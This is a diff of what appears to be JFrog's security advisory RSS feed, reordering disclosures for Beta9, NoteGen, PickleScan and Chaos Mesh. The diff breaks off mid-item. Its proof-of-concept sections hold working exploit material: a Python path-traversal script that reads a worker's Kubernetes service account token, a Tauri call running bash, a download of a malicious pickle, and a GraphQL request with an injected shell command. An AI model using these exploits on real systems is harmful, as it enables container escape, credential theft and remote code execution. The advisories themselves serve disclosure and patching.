@@ -4,7 +4,7 @@
         <title>JFrog Security Vulnerabilities</title>
         <link>https://research.jfrog.com/</link>
         <description>Latest vulnerability disclosures discovered by JFrog Security Research.</description>
-        <lastBuildDate>Tue, 22 Dec 2026 09:33:47 GMT</lastBuildDate>
+        <lastBuildDate>Tue, 22 Dec 2026 10:00:29 GMT</lastBuildDate>
         <docs>https://validator.w3.org/feed/docs/rss2.html</docs>
         <generator>Gridsome Feed Plugin</generator>
         <language>en</language>
@@ -138,6 +138,213 @@ https://gitlab.com/os85/httpx
 https://github.com/HoneyryderChuck/httpx
 https://rubygems.org/gems/httpx
 https://github.com/ohler55/oj/blob/develop/pages/Security.md
+]]></content:encoded>
+        </item>
+        <item>
+            <title><![CDATA[Beta9 is vulnerable to a Container Escape via Unvalidated Sandbox File Paths]]></title>
+            <link>https://research.jfrog.com/vulnerabilities/beta9-is-vulnerable-to-a-container-escape-via-unvalidated-sandbox-file-paths-cve-2026-120307/</link>
+            <guid>https://research.jfrog.com/vulnerabilities/beta9-is-vulnerable-to-a-container-escape-via-unvalidated-sandbox-file-paths-cve-2026-120307/</guid>
+            <pubDate>Sun, 01 Nov 2026 00:00:00 GMT</pubDate>
+            <description><![CDATA[CVE-2026-120307, CRITICAL, Beta9 is vulnerable to a Container Escape via Unvalidated Sandbox File Paths]]></description>
+            <content:encoded><![CDATA[
+## Summary
+
+Beta9 is vulnerable to a Container Escape via Unvalidated Sandbox File Paths
+
+
+## Component
+
+Beta9 worker (github.com/beam-cloud/beta9)
+
+## Affected versions
+
+worker < 0.1.756
+
+## Description
+
+The Beta9 worker serves the sandbox file API from outside the container. `getHostPathFromContainerPath` in `pkg/worker/container_server.go` turns the tenant's path into a worker path. If the unresolved path starts with a mount destination, including the default upload mount at `/tmp/.beta9`, the remainder is joined onto that mount's source with `filepath.Join`, which cleans parent-directory segments after the prefix check. A long enough run of those segments names any absolute path on the worker. A path that matches no mount is joined onto the container root and opened in the worker's filesystem, so an absolute symbolic link such as `/var/run` pointing at `/run` is followed against the worker root.
+
+Upload, download, stat, list, find-in-files, replace-in-files, and delete-file all call this helper. A tenant with a workspace token and one running sandbox can read, write, list, and delete files on the hosting worker as root, including files of other tenants on that machine. A read-only proof downloaded the worker pod's Kubernetes service account token through the file API for a path that did not exist inside the sandbox. In the shipped remote-node manifests that service account is bound to cluster-admin.
+
+Worker 0.1.756 opens these paths with `os.OpenRoot`, so parent-directory and symlink lookups stay inside the container root or the mount source. File operations refuse read-only mounts and do not write through a symlink swapped in after path resolution.
+
+## PoC
+
+<br>
+
+**Step 1 - Install the client**
+
+<br>
+
+A workspace token and one sandbox are the credentials a tenant already uses. The proof reads one path two ways and prints decoded token claims. It does not print the token, and it writes nothing.
+
+```
+pip install beta9
+```
+
+<br>
+
+**Step 2 - Save the comparison script**
+
+<br>
+
+```
+#!/usr/bin/env python3
+import argparse
+import base64
+import json
+
+from beta9.abstractions.base import set_channel
+from beta9.channel import Channel
+from beta9.clients.gateway import GatewayServiceStub, ListContainersRequest
+from beta9.clients.pod import PodSandboxDownloadFileRequest, PodServiceStub
+
+TOKEN_PATH = "/var/run/secrets/kubernetes.io/serviceaccount/token"
+TRAVERSAL = "/" + "../" * 16 + TOKEN_PATH.lstrip("/")
+
+
+def jwt_claims(token: str) -> dict:
+    try:
+        payload = token.split(".")[1]
+        payload += "=" * (-len(payload) % 4)
+        data = json.loads(base64.urlsafe_b64decode(payload))
+    except (IndexError, ValueError):
+        return {"note": "not a decodable JWT", "length": len(token)}
+    k8s = data.get("kubernetes.io", {})
+    return {
+        "sub": data.get("sub"),
+        "namespace": k8s.get("namespace"),
+        "pod": k8s.get("pod", {}).get("name"),
+    }
+
+
+def main() -> int:
+    ap = argparse.ArgumentParser()
+    ap.add_argument("--gateway", required=True, help="gateway address, host:port")
+    ap.add_argument("--token", required=True, help="beta9 workspace token")
+    ap.add_argument("--container-id", help="reuse this running sandbox")
+    ap.add_argument("--keep-container", action="store_true")
+    args = ap.parse_args()
+
+    channel = Channel(args.gateway, args.token)
+    set_channel(channel)
+    pod = PodServiceStub(channel)
+
+    from beta9 import Sandbox
+
+    container_id = args.container_id
+    if not container_id:
+        gw = GatewayServiceStub(channel)
+        running = [
+            c for c in gw.list_containers(ListContainersRequest()).containers
+            if c.status.upper() == "RUNNING" and c.container_id.startswith("sandbox-")
+        ]
+        if running:
+            container_id = running[0].container_id
+            print(f"[*] reusing running sandbox: {container_id}")
+
+    created = False
+    if container_id:
+        instance = Sandbox().connect(container_id)
+    else:
+        print("[*] creating a minimal sandbox ...")
+        instance = Sandbox(cpu=0.5, memory=256, keep_warm_seconds=300).create()
+        created = True
+    print(f"[*] using sandbox: {instance.container_id}\n")
+
+    try:
+        proc = instance.process.exec(
+            "sh", "-c", f"cat {TOKEN_PATH} 2>&1 || echo ABSENT_IN_CONTAINER"
+        )
+        proc.wait()
+        inside = (proc.stdout.read() + proc.stderr.read()).strip()
+
+        resp = pod.sandbox_download_file(
+            PodSandboxDownloadFileRequest(
+                container_id=instance.container_id, container_path=TRAVERSAL
+            )
+        )
+
+        print(f"===== INSIDE THE SANDBOX: {TOKEN_PATH} =====")
+        if "ABSENT_IN_CONTAINER" in inside or len(inside) < 100:
+            print(inside or "(no output)")
+        else:
+            print(f"(a {len(inside)}-byte file IS present inside the sandbox; value withheld)")
+        print(f"\n===== VIA THE FILE API: {TRAVERSAL} =====")
+        if not resp.ok or not resp.data:
+            print(f"read failed: {resp.error_msg or 'empty response'}")
+            print("\nNOT VULNERABLE: the file API returned nothing for the escaped path")
+            return 0
+
+        token = resp.data.decode().strip()
+        print(
+            f"a {len(token)}-byte Kubernetes service account token "
+            f"(raw value withheld), whose claims name:"
+        )
+        print(json.dumps(jwt_claims(token), indent=2))
+
+        print("\n===== VERDICT =====")
+        if "ABSENT_IN_CONTAINER" in inside:
+            print(
+                "VULNERABLE: the path does not exist inside the sandbox, yet the "
+                "file API returned the hosting worker's service account token. "
+                "The bytes were read from the worker's filesystem."
+            )
+        else:
+            print(
+                "VULNERABLE: the file API returned a token through an escaped "
+                "path; the claims above name the pod the token belongs to."
+            )
+        return 1
+    finally:
+        if created and not args.keep_container:
+            print(f"\n[*] terminating sandbox {instance.container_id}")
+            instance.terminate()
+
+
+if __name__ == "__main__":
+    raise SystemExit(main())
+```
+
+<br>
+
+**Step 3 - Compare the in-sandbox view with the file API**
+
+<br>
+
+```
+python3 poc_beta9_sandbox_token_diff.py --gateway gateway.example.com:443 --token $BETA9_TOKEN
+```
+
+<br>
+
+Expected output on a worker before 0.1.756. The token itself is withheld. The claims name the worker pod, which is a different name from the sandbox:
+
+```
+===== INSIDE THE SANDBOX: /var/run/secrets/kubernetes.io/serviceaccount/token =====
+cat: /var/run/secrets/kubernetes.io/serviceaccount/token: No such file or directory
+ABSENT_IN_CONTAINER
+
+===== VERDICT =====
+VULNERABLE: the path does not exist inside the sandbox, yet the file API returned the hosting worker's service account token. The bytes were read from the worker's filesystem.
+```
+
+<br>
+
+On worker 0.1.756 or later the same script prints `NOT VULNERABLE: the file API returned nothing for the escaped path`.
+
+## Vulnerability Mitigations
+
+Upgrade the Beta9 worker to 0.1.756 or later. Sandbox file APIs and workspace sync use `os.OpenRoot`, so parent-directory segments and symbolic links stay inside the container root or the mount source.
+
+The change is https://github.com/beam-cloud/beta9/pull/1897, commit a28bf12cf0007c792a25d8ed282b4e8bf6f30393, released as worker 0.1.756 on 2026-09-15.
+
+## References
+https://www.cve.org/CVERecord?id=CVE-2026-120307
+https://github.com/beam-cloud/beta9/pull/1897
+https://github.com/beam-cloud/beta9/commit/a28bf12cf0007c792a25d8ed282b4e8bf6f30393
+https://github.com/beam-cloud/beta9/releases/tag/worker-0.1.756
+https://github.com/beam-cloud/beta9
 ]]></content:encoded>
         </item>
         <item>
@@ -478,213 +685,6 @@ https://github.com/beam-cloud/beta9/releases/tag/gateway-0.1.776
 https://github.com/beam-cloud/beta9/releases/tag/worker-0.1.756
 https://github.com/beam-cloud/beta9/releases/tag/gateway-0.1.769
 https://github.com/beam-cloud/beta9/releases/tag/worker-0.1.745
-https://github.com/beam-cloud/beta9
-]]></content:encoded>
-        </item>
-        <item>
-            <title><![CDATA[Beta9 is vulnerable to a Container Escape via Unvalidated Sandbox File Paths]]></title>
-            <link>https://research.jfrog.com/vulnerabilities/beta9-is-vulnerable-to-a-container-escape-via-unvalidated-sandbox-file-paths-cve-2026-120307/</link>
-            <guid>https://research.jfrog.com/vulnerabilities/beta9-is-vulnerable-to-a-container-escape-via-unvalidated-sandbox-file-paths-cve-2026-120307/</guid>
-            <pubDate>Sun, 01 Nov 2026 00:00:00 GMT</pubDate>
-            <description><![CDATA[CVE-2026-120307, CRITICAL, Beta9 is vulnerable to a Container Escape via Unvalidated Sandbox File Paths]]></description>
-            <content:encoded><![CDATA[
-## Summary
-
-Beta9 is vulnerable to a Container Escape via Unvalidated Sandbox File Paths
-
-
-## Component
-
-Beta9 worker (github.com/beam-cloud/beta9)
-
-## Affected versions
-
-worker < 0.1.756
-
-## Description
-
-The Beta9 worker serves the sandbox file API from outside the container. `getHostPathFromContainerPath` in `pkg/worker/container_server.go` turns the tenant's path into a worker path. If the unresolved path starts with a mount destination, including the default upload mount at `/tmp/.beta9`, the remainder is joined onto that mount's source with `filepath.Join`, which cleans parent-directory segments after the prefix check. A long enough run of those segments names any absolute path on the worker. A path that matches no mount is joined onto the container root and opened in the worker's filesystem, so an absolute symbolic link such as `/var/run` pointing at `/run` is followed against the worker root.
-
-Upload, download, stat, list, find-in-files, replace-in-files, and delete-file all call this helper. A tenant with a workspace token and one running sandbox can read, write, list, and delete files on the hosting worker as root, including files of other tenants on that machine. A read-only proof downloaded the worker pod's Kubernetes service account token through the file API for a path that did not exist inside the sandbox. In the shipped remote-node manifests that service account is bound to cluster-admin.
-
-Worker 0.1.756 opens these paths with `os.OpenRoot`, so parent-directory and symlink lookups stay inside the container root or the mount source. File operations refuse read-only mounts and do not write through a symlink swapped in after path resolution.
-
-## PoC
-
-<br>
-
-**Step 1 - Install the client**
-
-<br>
-
-A workspace token and one sandbox are the credentials a tenant already uses. The proof reads one path two ways and prints decoded token claims. It does not print the token, and it writes nothing.
-
-```
-pip install beta9
-```
-
-<br>
-
-**Step 2 - Save the comparison script**
-
-<br>
-
-```
-#!/usr/bin/env python3
-import argparse
-import base64
-import json
-
-from beta9.abstractions.base import set_channel
-from beta9.channel import Channel
-from beta9.clients.gateway import GatewayServiceStub, ListContainersRequest
-from beta9.clients.pod import PodSandboxDownloadFileRequest, PodServiceStub
-
-TOKEN_PATH = "/var/run/secrets/kubernetes.io/serviceaccount/token"
-TRAVERSAL = "/" + "../" * 16 + TOKEN_PATH.lstrip("/")
-
-
-def jwt_claims(token: str) -> dict:
-    try:
-        payload = token.split(".")[1]
-        payload += "=" * (-len(payload) % 4)
-        data = json.loads(base64.urlsafe_b64decode(payload))
-    except (IndexError, ValueError):
-        return {"note": "not a decodable JWT", "length": len(token)}
-    k8s = data.get("kubernetes.io", {})
-    return {
-        "sub": data.get("sub"),
-        "namespace": k8s.get("namespace"),
-        "pod": k8s.get("pod", {}).get("name"),
-    }
-
-
-def main() -> int:
-    ap = argparse.ArgumentParser()
-    ap.add_argument("--gateway", required=True, help="gateway address, host:port")
-    ap.add_argument("--token", required=True, help="beta9 workspace token")
-    ap.add_argument("--container-id", help="reuse this running sandbox")
-    ap.add_argument("--keep-container", action="store_true")
-    args = ap.parse_args()
-
-    channel = Channel(args.gateway, args.token)
-    set_channel(channel)
-    pod = PodServiceStub(channel)
-
-    from beta9 import Sandbox
-
-    container_id = args.container_id
-    if not container_id:
-        gw = GatewayServiceStub(channel)
-        running = [
-            c for c in gw.list_containers(ListContainersRequest()).containers
-            if c.status.upper() == "RUNNING" and c.container_id.startswith("sandbox-")
-        ]
-        if running:
-            container_id = running[0].container_id
-            print(f"[*] reusing running sandbox: {container_id}")
-
-    created = False
-    if container_id:
-        instance = Sandbox().connect(container_id)
-    else:
-        print("[*] creating a minimal sandbox ...")
-        instance = Sandbox(cpu=0.5, memory=256, keep_warm_seconds=300).create()
-        created = True
-    print(f"[*] using sandbox: {instance.container_id}\n")
-
-    try:
-        proc = instance.process.exec(
-            "sh", "-c", f"cat {TOKEN_PATH} 2>&1 || echo ABSENT_IN_CONTAINER"
-        )
-        proc.wait()
-        inside = (proc.stdout.read() + proc.stderr.read()).strip()
-
-        resp = pod.sandbox_download_file(
-            PodSandboxDownloadFileRequest(
-                container_id=instance.container_id, container_path=TRAVERSAL
-            )
-        )
-
-        print(f"===== INSIDE THE SANDBOX: {TOKEN_PATH} =====")
-        if "ABSENT_IN_CONTAINER" in inside or len(inside) < 100:
-            print(inside or "(no output)")
-        else:
-            print(f"(a {len(inside)}-byte file IS present inside the sandbox; value withheld)")
-        print(f"\n===== VIA THE FILE API: {TRAVERSAL} =====")
-        if not resp.ok or not resp.data:
-            print(f"read failed: {resp.error_msg or 'empty response'}")
-            print("\nNOT VULNERABLE: the file API returned nothing for the escaped path")
-            return 0
-
-        token = resp.data.decode().strip()
-        print(
-            f"a {len(token)}-byte Kubernetes service account token "
-            f"(raw value withheld), whose claims name:"
-        )
-        print(json.dumps(jwt_claims(token), indent=2))
-
-        print("\n===== VERDICT =====")
-        if "ABSENT_IN_CONTAINER" in inside:
-            print(
-                "VULNERABLE: the path does not exist inside the sandbox, yet the "
-                "file API returned the hosting worker's service account token. "
-                "The bytes were read from the worker's filesystem."
-            )
-        else:
-            print(
-                "VULNERABLE: the file API returned a token through an escaped "
-                "path; the claims above name the pod the token belongs to."
-            )
-        return 1
-    finally:
-        if created and not args.keep_container:
-            print(f"\n[*] terminating sandbox {instance.container_id}")
-            instance.terminate()
-
-
-if __name__ == "__main__":
-    raise SystemExit(main())
-```
-
-<br>
-
-**Step 3 - Compare the in-sandbox view with the file API**
-
-<br>
-
-```
-python3 poc_beta9_sandbox_token_diff.py --gateway gateway.example.com:443 --token $BETA9_TOKEN
-```
-
-<br>
-
-Expected output on a worker before 0.1.756. The token itself is withheld. The claims name the worker pod, which is a different name from the sandbox:
-
-```
-===== INSIDE THE SANDBOX: /var/run/secrets/kubernetes.io/serviceaccount/token =====
-cat: /var/run/secrets/kubernetes.io/serviceaccount/token: No such file or directory
-ABSENT_IN_CONTAINER
-
-===== VERDICT =====
-VULNERABLE: the path does not exist inside the sandbox, yet the file API returned the hosting worker's service account token. The bytes were read from the worker's filesystem.
-```
-
-<br>
-
-On worker 0.1.756 or later the same script prints `NOT VULNERABLE: the file API returned nothing for the escaped path`.
-
-## Vulnerability Mitigations
-
-Upgrade the Beta9 worker to 0.1.756 or later. Sandbox file APIs and workspace sync use `os.OpenRoot`, so parent-directory segments and symbolic links stay inside the container root or the mount source.
-
-The change is https://github.com/beam-cloud/beta9/pull/1897, commit a28bf12cf0007c792a25d8ed282b4e8bf6f30393, released as worker 0.1.756 on 2026-09-15.
-
-## References
-https://www.cve.org/CVERecord?id=CVE-2026-120307
-https://github.com/beam-cloud/beta9/pull/1897
-https://github.com/beam-cloud/beta9/commit/a28bf12cf0007c792a25d8ed282b4e8bf6f30393
-https://github.com/beam-cloud/beta9/releases/tag/worker-0.1.756
 https://github.com/beam-cloud/beta9
 ]]></content:encoded>
         </item>
@@ -1756,6 +1756,74 @@ https://github.com/MoonshotAI/kimi-code/releases/tag/%40moonshot-ai%2Fkimi-code%
 ]]></content:encoded>
         </item>
         <item>
+            <title><![CDATA[NoteGen is vulnerable to Arbitrary OS Command Execution via Tauri shell:allow-execute for bash/python]]></title>
+            <link>https://research.jfrog.com/vulnerabilities/notegen-is-vulnerable-to-arbitrary-os-command-execution-via-tauri-shell-allow-execute-cve-2026-17497/</link>
+            <guid>https://research.jfrog.com/vulnerabilities/notegen-is-vulnerable-to-arbitrary-os-command-execution-via-tauri-shell-allow-execute-cve-2026-17497/</guid>
+            <pubDate>Sun, 26 Jul 2026 00:00:00 GMT</pubDate>
+            <description><![CDATA[CVE-2026-17497, HIGH, NoteGen is vulnerable to Arbitrary OS Command Execution via Tauri shell:allow-execute for bash/python]]></description>
+            <content:encoded><![CDATA[
+## Summary
+
+NoteGen is vulnerable to Arbitrary OS Command Execution via Tauri shell:allow-execute for bash/python
+
+
+## Component
+
+note-gen (NoteGen)
+
+## Affected versions
+
+< 0.32.0
+
+## Description
+
+NoteGen before 0.32.0 grants the Tauri shell plugin shell:allow-execute capability for bash, python, and python3 with arbitrary arguments in the default desktop capabilities. JavaScript running in the application webview can therefore invoke plugin:shell|execute to run attacker-controlled operating system commands with the privileges of the NoteGen process. In combination with script execution in the webview, for example via chat XSS (CVE-2026-17496), this enables full remote code execution on the user's machine.
+
+## PoC
+
+<br>
+
+**Step 1 - Obtain JavaScript execution in the NoteGen webview**
+
+<br>
+
+Use chat XSS (CVE-2026-17496) or another webview script sink so attacker JavaScript runs inside NoteGen < 0.32.0 on a default installation.
+
+<br>
+
+**Step 2 - Invoke the Tauri shell execute API**
+
+<br>
+
+From the webview, call:
+
+```javascript
+window.__TAURI__.core.invoke('plugin:shell|execute', {
+  program: 'bash',
+  args: ['-c', 'open -a Calculator'],
+  options: { cwd: null, env: null, encoding: 'utf-8' }
+});
+```
+
+<br>
+
+**Step 3 - Verify OS command execution**
+
+<br>
+
+Expected result: Calculator opens as the NoteGen user, proving arbitrary OS command execution via bash -c. The same path can read local files and exfiltrate them to an attacker-controlled server.
+
+## Vulnerability Mitigations
+
+Upgrade to NoteGen 0.32.0 or later. The fix removes shell:allow-execute entries that permitted bash, python, and python3 with attacker-controlled arguments from the default Tauri capabilities, closing the webview-to-OS command execution path.
+
+## References
+https://github.com/advisories/GHSA-r5ff-hq22-rhgv
+https://github.com/codexu/note-gen/commit/00064a4a8ec4177d51094ffb3e15bf0758009c1f
+https://github.com/codexu/note-gen/releases/tag/note-gen-v0.32.0
+]]></content:encoded>
+        </item>
+        <item>
             <title><![CDATA[NoteGen is vulnerable to Chat Preview XSS via Unsanitized AI/Skill HTML Rendering]]></title>
             <link>https://research.jfrog.com/vulnerabilities/notegen-is-vulnerable-to-chat-preview-xss-via-unsanitized-ai-skill-html-rendering-cve-2026-17496/</link>
             <guid>https://research.jfrog.com/vulnerabilities/notegen-is-vulnerable-to-chat-preview-xss-via-unsanitized-ai-skill-html-rendering-cve-2026-17496/</guid>
@@ -1833,74 +1901,6 @@ Upgrade to NoteGen 0.32.0 or later. The fix replaces unsanitized markdown-it HTM
 ## References
 https://github.com/advisories/GHSA-gwhc-vprp-gfcg
 https://github.com/codexu/note-gen/commit/ae3ba948c41d8a74b4a20f4c6f26fcdda2002298
-https://github.com/codexu/note-gen/releases/tag/note-gen-v0.32.0
-]]></content:encoded>
-        </item>
-        <item>
-            <title><![CDATA[NoteGen is vulnerable to Arbitrary OS Command Execution via Tauri shell:allow-execute for bash/python]]></title>
-            <link>https://research.jfrog.com/vulnerabilities/notegen-is-vulnerable-to-arbitrary-os-command-execution-via-tauri-shell-allow-execute-cve-2026-17497/</link>
-            <guid>https://research.jfrog.com/vulnerabilities/notegen-is-vulnerable-to-arbitrary-os-command-execution-via-tauri-shell-allow-execute-cve-2026-17497/</guid>
-            <pubDate>Sun, 26 Jul 2026 00:00:00 GMT</pubDate>
-            <description><![CDATA[CVE-2026-17497, HIGH, NoteGen is vulnerable to Arbitrary OS Command Execution via Tauri shell:allow-execute for bash/python]]></description>
-            <content:encoded><![CDATA[
-## Summary
-
-NoteGen is vulnerable to Arbitrary OS Command Execution via Tauri shell:allow-execute for bash/python
-
-
-## Component
-
-note-gen (NoteGen)
-
-## Affected versions
-
-< 0.32.0
-
-## Description
-
-NoteGen before 0.32.0 grants the Tauri shell plugin shell:allow-execute capability for bash, python, and python3 with arbitrary arguments in the default desktop capabilities. JavaScript running in the application webview can therefore invoke plugin:shell|execute to run attacker-controlled operating system commands with the privileges of the NoteGen process. In combination with script execution in the webview, for example via chat XSS (CVE-2026-17496), this enables full remote code execution on the user's machine.
-
-## PoC
-
-<br>
-
-**Step 1 - Obtain JavaScript execution in the NoteGen webview**
-
-<br>
-
-Use chat XSS (CVE-2026-17496) or another webview script sink so attacker JavaScript runs inside NoteGen < 0.32.0 on a default installation.
-
-<br>
-
-**Step 2 - Invoke the Tauri shell execute API**
-
-<br>
-
-From the webview, call:
-
-```javascript
-window.__TAURI__.core.invoke('plugin:shell|execute', {
-  program: 'bash',
-  args: ['-c', 'open -a Calculator'],
-  options: { cwd: null, env: null, encoding: 'utf-8' }
-});
-```
-
-<br>
-
-**Step 3 - Verify OS command execution**
-
-<br>
-
-Expected result: Calculator opens as the NoteGen user, proving arbitrary OS command execution via bash -c. The same path can read local files and exfiltrate them to an attacker-controlled server.
-
-## Vulnerability Mitigations
-
-Upgrade to NoteGen 0.32.0 or later. The fix removes shell:allow-execute entries that permitted bash, python, and python3 with attacker-controlled arguments from the default Tauri capabilities, closing the webview-to-OS command execution path.
-
-## References
-https://github.com/advisories/GHSA-r5ff-hq22-rhgv
-https://github.com/codexu/note-gen/commit/00064a4a8ec4177d51094ffb3e15bf0758009c1f
 https://github.com/codexu/note-gen/releases/tag/note-gen-v0.32.0
 ]]></content:encoded>
         </item>
@@ -3007,54 +3007,6 @@ No mitigations are supplied for this issue
 ]]></content:encoded>
         </item>
         <item>
-            <title><![CDATA[PickleScan Unsafe Globals Check Bypass via Submodule Imports]]></title>
-            <link>https://research.jfrog.com/vulnerabilities/picklescan-cve-2025-10157/</link>
-            <guid>https://research.jfrog.com/vulnerabilities/picklescan-cve-2025-10157/</guid>
-            <pubDate>Sun, 21 Sep 2025 00:00:00 GMT</pubDate>
-            <description><![CDATA[A bypass in PickleScan's unsafe globals check allows malicious code execution via submodules of dangerous packages.]]></description>
-            <content:encoded><![CDATA[
-## Summary
-
-A Protection Mechanism Failure vulnerability in picklescan allows a remote attacker to bypass the unsafe globals check. This is possible because the scanner performs an exact match for module names, allowing malicious payloads to be loaded via submodules of dangerous packages (e.g., `asyncio.unix_events` instead of `asyncio`). When the file, incorrectly deemed safe, is loaded, it can lead to malicious code execution.
-
-## Component
-
-[picklescan](https://pypi.org/project/picklescan/)
-
-## Affected versions
-
-( , 0.0.31)
-
-## Description
-
-The vulnerability exists in PickleScan's mechanism for identifying unsafe global imports in pickle files. The scanner checks for dangerous modules by comparing the imported module's name against a blocklist using an exact string match. An attacker can circumvent this check by importing a submodule of a dangerous package (e.g., `asyncio.unix_events`) instead of the parent package itself (`asyncio`). Because `asyncio.unix_events` is not an exact match for `asyncio` in the blocklist, PickleScan fails to flag the import as dangerous, allowing the malicious file to pass the scan.
-
-## PoC
-
-The following steps demonstrate the bypass.
-
-```bash
-# 1. Download a malicious pickle file that uses a submodule of a dangerous package.
-wget https://huggingface.co/iluem/linux_pkl/resolve/main/asyncio_asyncio_unix_events___UnixSubprocessTransport__start.pkl
-
-# 2. Scan the file with PickleScan.
-picklescan -p asyncio_asyncio_unix_events___UnixSubprocessTransport__start.pkl -g
-
-# Observed Result: PickleScan marks the import as "Suspicious" but fails to identify it as a "dangerous" import, allowing it to pass.
-# Expected Result: PickleScan should recognize any submodule of 'asyncio' as dangerous and flag the file as malicious.
-```
-
-## Vulnerability Mitigations
-
-No mitigations are supplied for this issue
-
-## References
-
-[GHSA](https://github.com/advisories/GHSA-f7qq-56ww-84cr)
-[NVD](https://nvd.nist.gov/vuln/detail/CVE-2025-10157)
-]]></content:encoded>
-        </item>
-        <item>
             <title><![CDATA[PickleScan Bypass via ZIP file bad CRC]]></title>
             <link>https://research.jfrog.com/vulnerabilities/picklescan-cve-2025-10156/</link>
             <guid>https://research.jfrog.com/vulnerabilities/picklescan-cve-2025-10156/</guid>
@@ -3105,58 +3057,51 @@ No mitigations are supplied for this issue
 ]]></content:encoded>
         </item>
         <item>
-            <title><![CDATA[Chaos Mesh cleanTcs command injection]]></title>
-            <link>https://research.jfrog.com/vulnerabilities/chaos-mesh-command-injection-clean-tcs-jfsa-2025-001449534/</link>
-            <guid>https://research.jfrog.com/vulnerabilities/chaos-mesh-command-injection-clean-tcs-jfsa-2025-001449534/</guid>
-            <pubDate>Mon, 15 Sep 2025 00:00:00 GMT</pubDate>
-            <description><![CDATA[CVE-2025-59359, CRITICAL, OS command injection in Chaos Mesh via the cleanTcs mutation]]></description>
+            <title><![CDATA[PickleScan Unsafe Globals Check Bypass via Submodule Imports]]></title>
+            <link>https://research.jfrog.com/vulnerabilities/picklescan-cve-2025-10157/</link>
+            <guid>https://research.jfrog.com/vulnerabilities/picklescan-cve-2025-10157/</guid>
+            <pubDate>Sun, 21 Sep 2025 00:00:00 GMT</pubDate>
+            <description><![CDATA[A bypass in PickleScan's unsafe globals check allows malicious code execution via submodules of dangerous packages.]]></description>
             <content:encoded><![CDATA[
 ## Summary
 
-OS command injection in Chaos Mesh via the cleanTcs mutation
+A Protection Mechanism Failure vulnerability in picklescan allows a remote attacker to bypass the unsafe globals check. This is possible because the scanner performs an exact match for module names, allowing malicious payloads to be loaded via submodules of dangerous packages (e.g., `asyncio.unix_events` instead of `asyncio`). When the file, incorrectly deemed safe, is loaded, it can lead to malicious code execution.
 
 ## Component
 
-github.com/chaos-mesh/chaos-mesh
+[picklescan](https://pypi.org/project/picklescan/)
 
 ## Affected versions
 
-(,2.7.2]
+( , 0.0.31)
 
 ## Description
 
-The cleanTcs mutation in Chaos Controller Manager is vulnerable to OS command injection. In conjunction with CVE-2025-59358, this allows  unauthenticated in-cluster attackers to perform remote code execution across the cluster.
+The vulnerability exists in PickleScan's mechanism for identifying unsafe global imports in pickle files. The scanner checks for dangerous modules by comparing the imported module's name against a blocklist using an exact string match. An attacker can circumvent this check by importing a submodule of a dangerous package (e.g., `asyncio.unix_events`) instead of the parent package itself (`asyncio`). Because `asyncio.unix_events` is not an exact match for `asyncio` in the blocklist, PickleScan fails to flag the import as dangerous, allowing the malicious file to pass the scan.
 
 ## PoC
 
-```shell
-curl -X POST http://10.111.136.129:10082/query -H 'Content-Type: application/json' -d '{
-    "query": "mutation MutatePod($namespace: String! = \"default\", $podName: String!, $devices: [String!]!) { pod(ns: $namespace, name: $podName) { pod { name namespace } cleanTcs(devices: $devices) } }",
-    "variables": {
-      "namespace": "kube-system",
-      "podName": "coredns-5dd5756b68-779rm",
-      "devices": ["eth0 root; touch /tmp/foo; "]
-    }
-  }'
+The following steps demonstrate the bypass.
 
+```bash
+# 1. Download a malicious pickle file that uses a submodule of a dangerous package.
+wget https://huggingface.co/iluem/linux_pkl/resolve/main/asyncio_asyncio_unix_events___UnixSubprocessTransport__start.pkl
+
+# 2. Scan the file with PickleScan.
+picklescan -p asyncio_asyncio_unix_events___UnixSubprocessTransport__start.pkl -g
+
+# Observed Result: PickleScan marks the import as "Suspicious" but fails to identify it as a "dangerous" import, allowing it to pass.
+# Expected Result: PickleScan should recognize any submodule of 'asyncio' as dangerous and flag the file as malicious.
 ```
 
 ## Vulnerability Mitigations
 
-If upgrading Chaos-Mesh to the fixed version is not possible, re-deploy the Helm chart and disable the **chaosctl** tool and port:
-
-```shell
-helm install chaos-mesh chaos-mesh/chaos-mesh -n=chaos-mesh --version 2.7.x --set enableCtrlServer=false
-```
-
-
+No mitigations are supplied for this issue
 
 ## References
 
-[Fix PR](https://github.com/chaos-mesh/chaos-mesh/pull/4702)
-
-[JFrog Technical Blog](https://jfrog.com/blog/chaotic-deputy-critical-vulnerabilities-in-chaos-mesh-lead-to-kubernetes-cluster-takeover)
-
+[GHSA](https://github.com/advisories/GHSA-f7qq-56ww-84cr)
+[NVD](https://nvd.nist.gov/vuln/detail/CVE-2025-10157)
 ]]></content:encoded>
         </item>
         <item>
@@ -3213,15 +3158,15 @@ helm install chaos-mesh chaos-mesh/chaos-mesh -n=chaos-mesh --version 2.7.x --se
 ]]></content:encoded>
         </item>
         <item>
-            <title><![CDATA[Chaos Mesh cleanIptables command injection]]></title>
-            <link>https://research.jfrog.com/vulnerabilities/chaos-mesh-command-injection-cleaniptables-jfsa-2025-001449536/</link>
-            <guid>https://research.jfrog.com/vulnerabilities/chaos-mesh-command-injection-cleaniptables-jfsa-2025-001449536/</guid>
+            <title><![CDATA[Chaos Mesh cleanTcs command injection]]></title>
+            <link>https://research.jfrog.com/vulnerabilities/chaos-mesh-command-injection-clean-tcs-jfsa-2025-001449534/</link>
+            <guid>https://research.jfrog.com/vulnerabilities/chaos-mesh-command-injection-clean-tcs-jfsa-2025-001449534/</guid>
             <pubDate>Mon, 15 Sep 2025 00:00:00 GMT</pubDate>
-            <description><![CDATA[CVE-2025-59361, CRITICAL, OS command injection in Chaos Mesh via the cleanIptables mutation]]></description>
+            <description><![CDATA[CVE-2025-59359, CRITICAL, OS command injection in Chaos Mesh via the cleanTcs mutation]]></description>
             <content:encoded><![CDATA[
 ## Summary
 
-OS command injection in Chaos Mesh via the cleanIptables mutation
+OS command injection in Chaos Mesh via the cleanTcs mutation
 
 ## Component
 
@@ -3233,21 +3178,21 @@ github.com/chaos-mesh/chaos-mesh
 
 ## Description
 
-The cleanIptables mutation in Chaos Controller Manager is vulnerable to OS command injection. In conjunction with CVE-2025-59358, this allows unauthenticated in-cluster attackers to perform remote code execution across the cluster.
-
+The cleanTcs mutation in Chaos Controller Manager is vulnerable to OS command injection. In conjunction with CVE-2025-59358, this allows  unauthenticated in-cluster attackers to perform remote code execution across the cluster.
 
 ## PoC
 
 ```shell
-curl -X POST -H "Content-Type: application/json" -d /
-'{"query": "mutation CleanIptablesInPod { 
-pod(ns: \"chaos-mesh\", name: \"chaos-dashboard-5c6575bd9f-b5tqg\") {
